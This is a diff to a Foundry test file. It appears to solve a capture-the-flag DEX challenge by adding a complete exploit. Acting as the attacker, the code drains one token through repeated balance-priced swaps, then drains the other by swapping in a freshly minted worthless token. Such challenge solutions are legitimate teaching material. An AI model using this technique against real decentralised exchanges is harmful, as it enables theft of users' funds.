@@ -34,7 +34,34 @@ contract DexTwoTest is Test {
     }
 
     function test_Exploit() public {
-       //Execute the attacker here.
+         vm.startPrank(attacker);
+        dexTwo.approve(address(dexTwo), type(uint256).max);
+
+        while (swappabletoken1.balanceOf(address(dexTwo)) > 0) {
+            if(swappabletoken1.balanceOf(attacker) > 0) {
+                uint256 attackerBal = swappabletoken1.balanceOf(attacker);
+                uint256 leftIndex2 = swappabletoken1.balanceOf(address(dexTwo));
+                uint256 swapAmt = attackerBal > leftIndex2 ? leftIndex2 : attackerBal;
+                dexTwo.swap(address(swappabletoken1), address(swappabletoken2), swapAmt);
+            } else { uint256 attackerBal = swappabletoken2.balanceOf(attacker);
+                uint256 leftIndex2 = swappabletoken2.balanceOf(address(dexTwo));
+                uint256 swapAmt = attackerBal > leftIndex2 ? leftIndex2 : attackerBal;
+                dexTwo.swap(address(swappabletoken2), address(swappabletoken1), swapAmt);
+            }
+        }
+
+        SwappableTokenTwo swappabletoken3 = new SwappableTokenTwo(address(dexTwo), "Swap3", "SW3", 100);
+        swappabletoken3.transfer(address(dexTwo), 1);
+        swappabletoken3.approve(address(dexTwo), type(uint256).max);
+        dexTwo.swap(address(swappabletoken3), address(swappabletoken2), swappabletoken3.balanceOf(address(dexTwo)));
+
+        console.log("Attacker balance of token1: ", swappabletoken1.balanceOf(attacker));
+        console.log("Attacker balance of token2: ", swappabletoken2.balanceOf(attacker));
+        console.log("Dex balance of token1: ", swappabletoken1.balanceOf(address(dexTwo)));
+        console.log("Dex balance of token2: ", swappabletoken2.balanceOf(address(dexTwo)));
+
+        vm.stopPrank();
+
 
         is_Drained();
     }
@@ -45,4 +72,3 @@ contract DexTwoTest is Test {
     }
 
 }
-
